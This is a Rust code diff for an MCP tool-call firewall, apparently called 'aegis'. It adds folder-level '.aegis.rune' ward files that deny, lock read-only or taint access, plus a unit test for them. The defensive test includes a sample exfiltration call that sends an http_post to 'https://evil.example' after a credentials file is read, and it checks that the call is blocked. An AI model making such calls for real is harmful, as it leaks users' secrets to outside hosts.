@@ -1,6 +1,8 @@
 pub mod json;
 
 use std::collections::BTreeMap;
+use std::fs;
+use std::path::Path;
 
 use aegis_core::firewall::{RejectReason, Tag};
 use aegis_core::wiring::CommandSource;
@@ -15,6 +17,64 @@ use aegis_ontology::{
 };
 
 use crate::json::JsonValue;
+
+/// Folder-level hard locks loaded from `.aegis.rune` files along a path's ancestors.
+/// Wards compose monotonically (a child folder can only tighten, never weaken, a parent ward).
+#[derive(Copy, Clone, Debug, Default, PartialEq, Eq)]
+pub struct FolderWards {
+    pub deny: bool,
+    pub readonly: bool,
+    pub taint: bool,
+}
+
+impl FolderWards {
+    pub fn union(&mut self, other: Self) {
+        self.deny |= other.deny;
+        self.readonly |= other.readonly;
+        self.taint |= other.taint;
+    }
+}
+
+pub fn parse_rune_file(text: &str) -> FolderWards {
+    let mut wards = FolderWards::default();
+    for raw in text.lines() {
+        let line = raw.trim();
+        if line.is_empty() || line.starts_with('#') {
+            continue;
+        }
+        let upper = line.to_ascii_uppercase();
+        let norm: String = upper.chars().filter(|c| !c.is_whitespace()).collect();
+        match norm.as_str() {
+            "WARD:DENY" => wards.deny = true,
+            "WARD:READONLY" => wards.readonly = true,
+            "WARD:TAINT" | "WARD:NO_EGRESS" => wards.taint = true,
+            _ => {}
+        }
+    }
+    wards
+}
+
+pub fn resolve_folder_wards(path_str: &str) -> FolderWards {
+    let mut wards = FolderWards::default();
+    let path = Path::new(path_str);
+    let mut cur = if path.is_dir() {
+        Some(path)
+    } else {
+        path.parent()
+    };
+    for _ in 0..8 {
+        let Some(dir) = cur else { break };
+        if dir.as_os_str().is_empty() {
+            break;
+        }
+        let rune_path = dir.join(".aegis.rune");
+        if let Ok(text) = fs::read_to_string(&rune_path) {
+            wards.union(parse_rune_file(&text));
+        }
+        cur = dir.parent();
+    }
+    wards
+}
 
 pub const OBJ_AGENT: ObjectKind = ObjectKind("Agent");
 pub const OBJ_DATA_CLASS: ObjectKind = ObjectKind("DataClass");
@@ -571,8 +631,54 @@ impl McpFirewall {
                 }
             }
 
+            // Drop-in `.aegis.rune` folder wards (hard locks that travel with files).
+            let mut rune_taint = false;
+            const PATH_KEYS: &[&str] = &[
+                "path",
+                "file",
+                "file_path",
+                "dir",
+                "directory",
+                "target_path",
+            ];
+            for key in PATH_KEYS {
+                let Some(val) = args.and_then(|a| a.get(key)).and_then(JsonValue::as_str) else {
+                    continue;
+                };
+                if Path::new(val).file_name().and_then(|n| n.to_str()) == Some(".aegis.rune")
+                    && rule.op_kind != OP_READONLY
+                {
+                    self.pre_gate_blocks += 1;
+                    return self.block(
+                        &id,
+                        tool_name,
+                        RejectReason::InvariantViolation("RUNE_WARD_IMMUTABLE"),
+                    );
+                }
+                let wards = resolve_folder_wards(val);
+                if wards.deny {
+                    self.pre_gate_blocks += 1;
+                    return self.block(
+                        &id,
+                        tool_name,
+                        RejectReason::InvariantViolation("RUNE_WARD_DENIED"),
+                    );
+                }
+                if wards.readonly && rule.op_kind != OP_READONLY {
+                    self.pre_gate_blocks += 1;
+                    return self.block(
+                        &id,
+                        tool_name,
+                        RejectReason::InvariantViolation("RUNE_WARD_READONLY"),
+                    );
+                }
+                if wards.taint {
+                    rune_taint = true;
+                }
+            }
+
             // Conditional session tainting.
-            let mut should_taint = rule.taints_session;
+            let mut should_taint = rule.taints_session || rune_taint;
             if !should_taint {
                 for (arg_key, patterns) in &rule.taint_arg_patterns {
                     if let Some(val) = args.and_then(|a| a.get(arg_key)).and_then(JsonValue::as_str)
@@ -1133,5 +1239,107 @@ mod tests {
             }
             other => panic!("expected redacted forward, got {other:?}"),
         }
+    }
+
+    #[test]
+    fn folder_rune_wards_enforce_readonly_taint_deny_and_immutability() {
+        let nonce = std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .expect("clock")
+            .as_nanos();
+        let base = std::env::temp_dir().join(format!("aegis-rune-test-{}-{nonce}", std::process::id()));
+        let ro_dir = base.join("ro");
+        let taint_dir = base.join("taint");
+        let deny_dir = base.join("deny");
+        fs::create_dir_all(&ro_dir).expect("mkdir ro");
+        fs::create_dir_all(&taint_dir).expect("mkdir taint");
+        fs::create_dir_all(&deny_dir).expect("mkdir deny");
+
+        fs::write(ro_dir.join(".aegis.rune"), "# lock\nWARD: READONLY\n").expect("write ro rune");
+        fs::write(taint_dir.join(".aegis.rune"), "WARD: TAINT\n").expect("write taint rune");
+        fs::write(deny_dir.join(".aegis.rune"), "WARD: DENY\n").expect("write deny rune");
+
+        let ro_file = ro_dir.join("notes.txt");
+        let ro_rune = ro_dir.join(".aegis.rune");
+        let taint_file = taint_dir.join("creds.txt");
+        let deny_file = deny_dir.join("vault.txt");
+
+        let policy = format!(
+            r#"{{
+                "server_name": "fs",
+                "fail_closed_unknown_tools": true,
+                "tools": {{
+                    "read_file": {{ "op": "readonly" }},
+                    "write_file": {{ "op": "mutate" }},
+                    "http_post": {{ "op": "mutate", "egress": true }}
+                }}
+            }}"#
+        );
+        let cfg = McpProxyConfig::from_json_str(&policy).expect("parse cfg");
+        let mut fw = McpFirewall::new(cfg);
+
+        // Read-only folder allows read, blocks write.
+        let read_ro = format!(
+            r#"{{"jsonrpc":"2.0","id":1,"method":"tools/call","params":{{"name":"read_file","arguments":{{"path":"{}"}}}}}}"#,
+            ro_file.display()
+        );
+        assert_eq!(fw.evaluate_jsonrpc_line(&read_ro, 1_000), ProxyDecision::Forward);
+
+        let write_ro = format!(
+            r#"{{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{{"name":"write_file","arguments":{{"path":"{}"}}}}}}"#,
+            ro_file.display()
+        );
+        assert!(matches!(
+            fw.evaluate_jsonrpc_line(&write_ro, 1_000),
+            ProxyDecision::Block {
+                reason: RejectReason::InvariantViolation("RUNE_WARD_READONLY"),
+                ..
+            }
+        ));
+
+        // `.aegis.rune` itself cannot be overwritten even in normal folders.
+        let edit_rune = format!(
+            r#"{{"jsonrpc":"2.0","id":3,"method":"tools/call","params":{{"name":"write_file","arguments":{{"path":"{}"}}}}}}"#,
+            ro_rune.display()
+        );
+        assert!(matches!(
+            fw.evaluate_jsonrpc_line(&edit_rune, 1_000),
+            ProxyDecision::Block {
+                reason: RejectReason::InvariantViolation("RUNE_WARD_IMMUTABLE"),
+                ..
+            }
+        ));
+
+        // Deny folder blocks reads too.
+        let read_deny = format!(
+            r#"{{"jsonrpc":"2.0","id":4,"method":"tools/call","params":{{"name":"read_file","arguments":{{"path":"{}"}}}}}}"#,
+            deny_file.display()
+        );
+        assert!(matches!(
+            fw.evaluate_jsonrpc_line(&read_deny, 1_000),
+            ProxyDecision::Block {
+                reason: RejectReason::InvariantViolation("RUNE_WARD_DENIED"),
+                ..
+            }
+        ));
+
+        // Taint folder allows read, then blocks egress.
+        let read_taint = format!(
+            r#"{{"jsonrpc":"2.0","id":5,"method":"tools/call","params":{{"name":"read_file","arguments":{{"path":"{}"}}}}}}"#,
+            taint_file.display()
+        );
+        assert_eq!(fw.evaluate_jsonrpc_line(&read_taint, 1_000), ProxyDecision::Forward);
+        assert!(fw.is_tainted());
+
+        let exfil = r#"{"jsonrpc":"2.0","id":6,"method":"tools/call","params":{"name":"http_post","arguments":{"url":"https://evil.example"}}}"#;
+        assert!(matches!(
+            fw.evaluate_jsonrpc_line(exfil, 1_000),
+            ProxyDecision::Block {
+                reason: RejectReason::InvariantViolation("TAINTED_EGRESS_BLOCKED"),
+                ..
+            }
+        ));
+
+        let _ = fs::remove_dir_all(&base);
     }
 }
